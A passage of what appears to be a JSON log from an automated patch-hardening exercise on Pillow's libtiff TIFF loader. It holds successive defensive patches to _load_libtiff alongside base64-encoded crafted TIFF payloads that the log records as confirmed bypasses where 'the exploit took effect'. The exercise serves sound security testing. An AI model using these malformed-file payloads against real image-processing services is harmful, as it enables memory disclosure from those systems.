6])\n                        break\n                    if m in (0xD9, 0xDA):\n                        break\n                    if m == 0x01 or 0xD0 <= m <= 0xD8:\n                        continue\n                    if p + 2 > L:\n                        break\n                    p += (buf[p] << 8) | buf[p + 1]\n                j = i % nper if nper else i\n                if tiled:\n                    x0 = (j % across) * tw\n                    y0 = (j // across) * th\n                    rows = min(th, H - y0)\n                    cols = min(tw, W - x0)\n                else:\n                    x0 = 0\n                    y0 = j * rps\n                    rows = min(rps, H - y0)\n                    cols = W\n                if rows <= 0 or cols <= 0:\n                    continue\n                if dims is None or dims[0] == 0 or dims[1] == 0:\n                    bad = True\n                    break\n                jh, jw = dims\n                if jh < rows:\n                    boxes.append((x0, y0 + jh, x0 + cols, y0 + rows))\n                if jw < cols:\n                    boxes.append((x0 + jw, y0, x0 + cols, y0 + min(jh, rows)))\n        finally:\n            fp.seek(pos)\n    except Exception:\n        boxes = []\n    if bad:\n        raise Blocked(\"JPEG strip/tile without frame header\", instead=OSError(-2))\n    if not boxes:\n        return original(self)\n    orient = tags.get(274, 1)\n    if orient not in (None, 1) or (planar == 2 and spp > 1) or not rawmode:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    try:\n        fill = Image.frombytes(self.mode, (1, 1), bytes(16), \"raw\", rawmode).getpixel((0, 0))\n    except Exception:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    res = original(self)\n    for box in boxes:\n        if box[2] > box[0] and box[3] > box[1]:\n            self.im.paste(fill, box)\n    return res\n",
+   "mode": "whitebox",
+   "red_tried": 2,
+   "red_rejected": 0,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAIAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    }
+   ],
+   "bypasses": [
+    "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+    "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAIAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z"
+   ],
+   "false_positives": [],
+   "outcome": "broken_by_red"
+  },
+  {
+   "round": 4,
+   "patch": "def _load_libtiff(self):\n    tags = self.tag_v2\n    try:\n        rawmode = self.tile[0][3][0]\n    except Exception:\n        rawmode = None\n    try:\n        comp = tags.get(259)\n        planar = tags.get(284, 1)\n        spp = tags.get(277, 1)\n        bps = tags.get(258, (1,))\n        if isinstance(bps, tuple):\n            bps = bps[0] if bps else 1\n        tiled = (322 in tags) or (323 in tags)\n    except Exception:\n        comp = None\n        tiled = False\n        planar = 1\n        spp = 1\n        bps = 1\n    if tiled and rawmode and planar == 1:\n        stored = spp * bps\n        if stored >= 8:\n            n = None\n            for k in range(1, 17):\n                try:\n                    Image.frombytes(self.mode, (1, 1), bytes(k), \"raw\", rawmode)\n                    n = k\n                    break\n                except Exception:\n                    pass\n            if n and n * 8 > stored:\n                raise Blocked(\"tile row size exceeds tile buffer\", instead=OSError(-2))\n    if comp != 7:\n        return original(self)\n    boxes = []\n    bad = False\n    try:\n        W, H = self.size\n        tw = th = rps = 0\n        if tiled:\n            tw = tags.get(322) or 0\n            th = tags.get(323) or 0\n            if isinstance(tw, tuple):\n                tw = tw[0] if tw else 0\n            if isinstance(th, tuple):\n                th = th[0] if th else 0\n            tw = int(tw)\n            th = int(th)\n            if tw <= 0 or th <= 0:\n                bad = True\n        else:\n            rps = tags.get(278, H) or H\n            if isinstance(rps, tuple):\n                rps = rps[0] if rps else H\n            rps = int(rps)\n            if rps > H or rps <= 0:\n                rps = H\n        c1 = tags.get(279)\n        c2 = tags.get(325)\n        pairs = []\n        for ot, cn in ((273, c1 if c1 is not None else c2), (324, c2 if c2 is not None else c1)):\n            o = tags.get(ot)\n            if o is None:\n                continue\n            if not isinstance(o, tuple):\n                o = (o,)\n            if cn is None:\n                cn = ()\n            if not isinstance(cn, tuple):\n                cn = (cn,)\n            pairs.append((o, cn))\n        fp = self.fp\n        pos = fp.tell()\n        sofs = (0xC0, 0xC1, 0xC2, 0xC3, 0xC5, 0xC6, 0xC7, 0xC9, 0xCA, 0xCB, 0xCD, 0xCE, 0xCF)\n        try:\n            fp.seek(0, 2)\n            fsize = fp.tell()\n            across = 1\n            if tiled and tw > 0:\n                across = (W + tw - 1) // tw\n            for offs, cnts in pairs:\n                if bad:\n                    break\n                nper = len(offs)\n                if planar == 2 and spp > 1:\n                    nper = max(1, len(offs) // spp)\n                for i in range(len(offs)):\n                    off = int(offs[i])\n                    cnt = int(cnts[i]) if i < len(cnts) and cnts[i] else 0\n                    if off >= fsize:\n                        continue\n                    lim = cnt if cnt > 0 else fsize - off\n                    if lim > (16 << 20):\n                        lim = 16 << 20\n                    fp.seek(off)\n                    buf = fp.read(lim)\n                    if buf[:2] != b\"\\xff\\xd8\":\n                        continue\n                    L = len(buf)\n                    p = 2\n                    dims = None\n                    it = 0\n                    while it < 100000:\n                        it += 1\n                        p = buf.find(b\"\\xff\", p)\n                        if p < 0:\n                            break\n                        q = p + 1\n                        while q < L and buf[q] == 0xFF:\n                            q += 1\n                        if q >= L:\n                            break\n                        m = buf[q]\n                        p = q + 1\n                        if m == 0:\n                            continue\n                        if m in sofs:\n                            if p + 7 <= L:\n                                dims = ((buf[p + 3] << 8) | buf[p + 4], (buf[p + 5] << 8) | buf[p + 6])\n                            break\n                        if m in (0xD9, 0xDA):\n                            break\n                        if m == 0x01 or 0xD0 <= m <= 0xD8:\n                            continue\n                        if p + 2 > L:\n                            break\n                        p += (buf[p] << 8) | buf[p + 1]\n                    j = i % nper if nper else i\n                    if tiled:\n                        x0 = (j % across) * tw\n                        y0 = (j // across) * th\n                        rows = min(th, H - y0)\n                        cols = min(tw, W - x0)\n                    else:\n                        x0 = 0\n                        y0 = j * rps\n                        rows = min(rps, H - y0)\n                        cols = W\n                    if rows <= 0 or cols <= 0:\n                        continue\n                    if dims is None or dims[0] == 0 or dims[1] == 0:\n                        bad = True\n                        break\n                    jh, jw = dims\n                    if jh < rows:\n                        boxes.append((x0, y0 + jh, x0 + cols, y0 + rows))\n                    if jw < cols:\n                        boxes.append((x0 + jw, y0, x0 + cols, y0 + min(jh, rows)))\n        finally:\n            fp.seek(pos)\n    except Exception:\n        boxes = []\n    if bad:\n        raise Blocked(\"malformed JPEG strip/tile\", instead=OSError(-2))\n    if not boxes:\n        return original(self)\n    orient = tags.get(274, 1)\n    if orient not in (None, 1) or (planar == 2 and spp > 1) or not rawmode:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    try:\n        fill = Image.frombytes(self.mode, (1, 1), bytes(16), \"raw\", rawmode).getpixel((0, 0))\n    except Exception:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    res = original(self)\n    for box in boxes:\n        if box[2] > box[0] and box[3] > box[1]:\n            self.im.paste(fill, box)\n    return res\n",
+   "mode": "whitebox",
+   "red_tried": 4,
+   "red_rejected": 1,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAJAAABAwABAAAAAAIAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAABQAAAAAAAAD//wAQAQ==",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAIAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAIAABcBBAABAAAABAAAAAAAAAD/ABAB",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABUBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEQBBAABAAAAhgAAAEUBBAABAAAABAAAAAAAAAD/ABAB",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAIAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAbgAAABUBAwABAAAAAQAAABYBAgAEAAAAYWJjAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "not an exploit even without the upatch",
+     "original": "raised (OSError)",
+     "patched": "raised (OSError)",
+     "reached": true
+    }
+   ],
+   "bypasses": [
+    "SUkqAAgAAAAJAAABAwABAAAAAAIAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAABQAAAAAAAAD//wAQAQ==",
+    "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAIAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAIAABcBBAABAAAABAAAAAAAAAD/ABAB",
+    "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAAAQAAAAMBAwABAAAABAAAAAYBAwABAAAAAAAAABUBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEQBBAABAAAAhgAAAEUBBAABAAAABAAAAAAAAAD/ABAB"
+   ],
+   "false_positives": [],
+   "outcome": "broken_by_red"
+  },
+  {
+   "round": 5,
+   "patch": "def _load_libtiff(self):\n    tags = self.tag_v2\n    try:\n        rawmode = self.tile[0][3][0]\n    except Exception:\n        rawmode = None\n    try:\n        comp = tags.get(259)\n        planar = tags.get(284, 1)\n        spp = tags.get(277, 1)\n        bps = tags.get(258, (1,))\n        if isinstance(bps, tuple):\n            bps = bps[0] if bps else 1\n        tiled = (322 in tags) or (323 in tags)\n    except Exception:\n        comp = None\n        tiled = False\n        planar = 1\n        spp = 1\n        bps = 1\n    if isinstance(comp, tuple):\n        comp = comp[0] if comp else None\n    if tiled and rawmode and planar == 1:\n        stored = spp * bps\n        if stored >= 8:\n            n = None\n            for k in range(1, 17):\n                try:\n                    Image.frombytes(self.mode, (1, 1), bytes(k), \"raw\", rawmode)\n                    n = k\n                    break\n                except Exception:\n                    pass\n            if n and n * 8 > stored:\n                raise Blocked(\"tile row size exceeds tile buffer\", instead=OSError(-2))\n    if comp == 4:\n        leak = False\n        try:\n            def sc(v, d):\n                if isinstance(v, tuple):\n                    v = v[0] if v else d\n                if v is None:\n                    return d\n                return int(v)\n\n            def le(v, k):\n                return (int(v) & ((1 << (8 * k)) - 1)).to_bytes(k, \"little\")\n\n            W, H = self.size\n            phot = sc(tags.get(262), 0)\n            fo = sc(tags.get(266), 1)\n            t6 = sc(tags.get(293), 0)\n            eofb = \"000000000001000000000001\"\n\n            def synth(rows, black):\n                if black:\n                    bits = \"0101\" + \"11\" * (rows - 1)\n                else:\n                    bits = \"1\" * rows\n                bits += eofb\n                bits += \"0\" * ((-len(bits)) % 8)\n                out = bytearray()\n                for i in range(0, len(bits), 8):\n                    b = int(bits[i:i + 8], 2)\n                    if fo == 2:\n                        r = 0\n                        for k in range(8):\n                            if (b >> k) & 1:\n                                r |= 1 << (7 - k)\n                        b = r\n                    out.append(b)\n                return bytes(out)\n\n            if tiled:\n                tw = sc(tags.get(322), 0)\n                th = sc(tags.get(323), 0)\n                offs = tags.get(324)\n                cnts = tags.get(325)\n            else:\n                rps = sc(tags.get(278), H)\n                if rps <= 0 or rps > H:\n                    rps = H\n                offs = tags.get(273)\n                cnts = tags.get(279)\n            if not isinstance(offs, tuple):\n                offs = (offs,) if offs is not None else ()\n            if not isinstance(cnts, tuple):\n                cnts = (cnts,) if cnts is not None else ()\n            ok = spp == 1 and W > 0 and H > 0\n            if tiled:\n                ok = ok and tw > 0 and th > 0\n                if ok:\n                    across = (W + tw - 1) // tw\n                    down = (H + th - 1) // th\n                    need = across * down\n            else:\n                need = (H + rps - 1) // rps\n            ok = ok and len(offs) >= need and len(cnts) >= need\n            if ok:\n                fp = self.fp\n                pos = fp.tell()\n                real = []\n                try:\n                    for i in range(need):\n                        c = int(cnts[i])\n                        if c <= 0:\n                            ok = False\n                            break\n                        if c > (64 << 20):\n                            c = 64 << 20\n                        fp.seek(int(offs[i]))\n                        real.append(fp.read(c))\n                finally:\n                    fp.seek(pos)\n            if ok:\n                boxes = []\n                if tiled:\n                    Wn = 2 * across * tw\n                    Hn = H\n                    for r in range(down):\n                        for c in range(across):\n                            x = (2 * c + 1) * tw\n                            y = r * th\n                            boxes.append((x, y, x + min(tw, W - c * tw), y + min(th, H - y)))\n                else:\n                    last = H - (need - 1) * rps\n                    Wn = W\n                    Hn = (2 * need - 1) * rps + last\n                    for k in range(need):\n                        y = (2 * k + 1) * rps\n                        boxes.append((0, y, W, y + min(rps, H - k * rps)))\n\n                def mk(black):\n                    chunks = []\n                    if tiled:\n                        s = synth(th, black)\n                        for r in range(down):\n                            for c in range(across):\n                                chunks.append(s)\n                                chunks.append(real[r * across + c])\n                    else:\n                        s = synth(rps, black)\n                        for k in range(need):\n                            chunks.append(s)\n                            chunks.append(real[k])\n                    ent = [(256, 4, [Wn]), (257, 4, [Hn]), (258, 3, [1]), (259, 3, [4]),\n                           (262, 3, [phot]), (266, 3, [fo]), (277, 3, [1]), (293, 4, [t6])]\n                    if tiled:\n                        ent += [(322, 4, [tw]), (323, 4, [th]), (324, 4, None),\n                                (325, 4, [len(c) for c in chunks])]\n                    else:\n                        ent += [(273, 4, None), (278, 4, [rps]),\n                                (279, 4, [len(c) for c in chunks])]\n                    ent.sort(key=lambda e: e[0])\n                    n = len(chunks)\n                    base = 8 + 2 + 12 * len(ent) + 4\n                    arrsz = 4 * n if n > 1 else 0\n                    p = base + 2 * arrsz\n                    doffs = []\n                    for c in chunks:\n                        doffs.append(p)\n                        p += len(c)\n                    out = bytearray(b\"II*\\x00\" + le(8, 4) + le(len(ent), 2))\n                    for tag, typ, vals in ent:\n                        if vals is None:\n                            vals = doffs\n                        arrpos = base if tag in (273, 324) else base + arrsz\n                        if len(vals) == 1:\n                            v = (le(vals[0], 2) + b\"\\x00\\x00\") if typ == 3 else le(vals[0], 4)\n                        else:\n                            v = le(arrpos, 4)\n                        out += le(tag, 2) + le(typ, 2) + le(len(vals), 4) + v\n                    out += le(0, 4)\n                    if n > 1:\n                        for v in doffs:\n                            out += le(v, 4)\n                        for c in chunks:\n                            out += le(len(c), 4)\n                    for c in chunks:\n                        out += c\n                    return bytes(out)\n\n                saved = Image.MAX_IMAGE_PIXELS\n                Image.MAX_IMAGE_PIXELS = None\n                try:\n                    res = []\n                    for black in (False, True):\n                        im2 = Image.open(io.BytesIO(mk(black)))\n                        original(im2)\n                        res.append(b\"\".join(im2.crop(bx).tobytes() for bx in boxes))\n                finally:\n                    Image.MAX_IMAGE_PIXELS = saved\n                if res[0] != res[1]:\n                    leak = True\n        except Exception:\n            leak = False\n        if leak:\n            raise Blocked(\"short Group 4 strip/tile\", instead=OSError(-2))\n        return original(self)\n    if comp != 7:\n        return original(self)\n    boxes = []\n    bad = False\n    try:\n        W, H = self.size\n        tw = th = rps = 0\n        if tiled:\n            tw = tags.get(322) or 0\n            th = tags.get(323) or 0\n            if isinstance(tw, tuple):\n                tw = tw[0] if tw else 0\n            if isinstance(th, tuple):\n                th = th[0] if th else 0\n            tw = int(tw)\n            th = int(th)\n            if tw <= 0 or th <= 0:\n                bad = True\n        else:\n            rps = tags.get(278, H) or H\n            if isinstance(rps, tuple):\n                rps = rps[0] if rps else H\n            rps = int(rps)\n            if rps > H or rps <= 0:\n                rps = H\n        c1 = tags.get(279)\n        c2 = tags.get(325)\n        pairs = []\n        for ot, cn in ((273, c1 if c1 is not None else c2), (324, c2 if c2 is not None else c1)):\n            o = tags.get(ot)\n            if o is None:\n                continue\n            if not isinstance(o, tuple):\n                o = (o,)\n            if cn is None:\n                cn = ()\n            if not isinstance(cn, tuple):\n                cn = (cn,)\n            pairs.append((o, cn))\n        fp = self.fp\n        pos = fp.tell()\n        sofs = (0xC0, 0xC1, 0xC2, 0xC3, 0xC5, 0xC6, 0xC7, 0xC9, 0xCA, 0xCB, 0xCD, 0xCE, 0xCF)\n        try:\n            fp.seek(0, 2)\n            fsize = fp.tell()\n            across = 1\n            if tiled and tw > 0:\n                across = (W + tw - 1) // tw\n            for offs, cnts in pairs:\n                if bad:\n                    break\n                nper = len(offs)\n                if planar == 2 and spp > 1:\n                    nper = max(1, len(offs) // spp)\n                for i in range(len(offs)):\n                    off = int(offs[i])\n                    cnt = int(cnts[i]) if i < len(cnts) and cnts[i] else 0\n                    if off >= fsize:\n                        continue\n                    lim = cnt if cnt > 0 else fsize - off\n                    if lim > (16 << 20):\n                        lim = 16 << 20\n                    fp.seek(off)\n                    buf = fp.read(lim)\n                    if buf[:2] != b\"\\xff\\xd8\":\n                        continue\n                    L = len(buf)\n                    p = 2\n                    dims = None\n                    it = 0\n                    while it < 100000:\n                        it += 1\n                        p = buf.find(b\"\\xff\", p)\n                        if p < 0:\n                            break\n                        q = p + 1\n                        while q < L and buf[q] == 0xFF:\n                            q += 1\n                        if q >= L:\n                            break\n                        m = buf[q]\n                        p = q + 1\n                        if m == 0:\n                            continue\n                        if m in sofs:\n                            if p + 7 <= L:\n                                dims = ((buf[p + 3] << 8) | buf[p + 4], (buf[p + 5] << 8) | buf[p + 6])\n                            break\n                        if m in (0xD9, 0xDA):\n                            break\n                        if m == 0x01 or 0xD0 <= m <= 0xD8:\n                            continue\n                        if p + 2 > L:\n                            break\n                        p += (buf[p] << 8) | buf[p + 1]\n                    j = i % nper if nper else i\n                    if tiled:\n                        x0 = (j % across) * tw\n                        y0 = (j // across) * th\n                        rows = min(th, H - y0)\n                        cols = min(tw, W - x0)\n                    else:\n                        x0 = 0\n                        y0 = j * rps\n                        rows = min(rps, H - y0)\n                        cols = W\n                    if rows <= 0 or cols <= 0:\n                        continue\n                    if dims is None or dims[0] == 0 or dims[1] == 0:\n                        bad = True\n                        break\n                    jh, jw = dims\n                    if jh < rows:\n                        boxes.append((x0, y0 + jh, x0 + cols, y0 + rows))\n                    if jw < cols:\n                        boxes.append((x0 + jw, y0, x0 + cols, y0 + min(jh, rows)))\n        finally:\n            fp.seek(pos)\n    except Exception:\n        boxes = []\n    if bad:\n        raise Blocked(\"malformed JPEG strip/tile\", instead=OSError(-2))\n    if not boxes:\n        return original(self)\n    orient = tags.get(274, 1)\n    if orient not in (None, 1) or (planar == 2 and spp > 1) or not rawmode:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    try:\n        fill = Image.frombytes(self.mode, (1, 1), bytes(16), \"raw\", rawmode).getpixel((0, 0))\n    except Exception:\n        raise Blocked(\"short JPEG strip/tile\", instead=OSError(-2))\n    res = original(self)\n    for box in boxes:\n        if box[2] > box[0] and box[3] > box[1]:\n            self.im.paste(fill, box)\n    return res\n",
+   "mode": "whitebox",
+   "red_tried": 4,
+   "red_rejected": 1,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAlQAAABEBBAABAAAAhgAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAAlAAAAAAAAAD/2P/AAAsIAQABAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAhgAAABEBBAABAAAAlQAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAAlAAAAAAAAAD/2P/AAAsIAQABAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "not an exploit even without the upatch",
+     "original": "raised (OSError)",
+     "patched": "raised (OSError)",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABYBAwABAAAACAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAhgAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEMBAwABAAAAEAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    }
+   ],
+   "bypasses": [
+    "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAlQAAABEBBAABAAAAhgAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABcBBAABAAAAlAAAAAAAAAD/2P/AAAsIAQABAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+    "SUkqAAgAAAAJAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAegAAABUBAwABAAAAAQAAABYBAwABAAAAAAEAABYBAwABAAAACAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z",
+    "SUkqAAgAAAAKAAABAwABAAAAAAEAAAEBAwABAAAAAAEAAAIBAwABAAAACAAAAAMBAwABAAAABwAAAAYBAwABAAAAAQAAABEBBAABAAAAhgAAABYBAwABAAAAAQAAAEIBAwABAAAAAAEAAEMBAwABAAAAAAEAAEMBAwABAAAAEAAAAAAAAAD/2P/bAEMAAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAQEBAf/AAAsIAAgBAAEBEQD/xAAUAAEAAAAAAAAAAAAAAAAAAAAA/8QAFBABAAAAAAAAAAAAAAAAAAAAAP/aAAgBAQAAPwAAAAAAAAAAAP/Z"
+   ],
+   "false_positives": [],
+   "outcome": "broken_by_red"
+  },
+  {
+   "round": 6,
+   "patch": "def _load_libtiff(self):\n    tags = self.tag_v2\n    try:\n        ifd_off = getattr_free = None\n        ifd_off = tags.offset\n        big = bool(tags._bigtiff) if hasattr(tags, \"_bigtiff\") else False\n        endian = tags._endian if hasattr(tags, \"_endian\") else \"<\"\n    except Exception:\n        ifd_off = None\n        big = False\n        endian = \"<\"\n    if ifd_off is not None:\n        dup = False\n        try:\n            bo = \"big\" if endian == \">\" else \"little\"\n            fp0 = self.fp\n            pos0 = fp0.tell()\n            try:\n                fp0.seek(int(ifd_off))\n                if big:\n                    hdr = fp0.read(8)\n                    cnt = int.from_bytes(hdr, bo) if len(hdr) == 8 else 0\n                    esz = 20\n                else:\n                    hdr = fp0.read(2)\n                    cnt = int.from_bytes(hdr, bo) if len(hdr) == 2 else 0\n                    esz = 12\n                if cnt > 65535:\n                    cnt = 65535\n         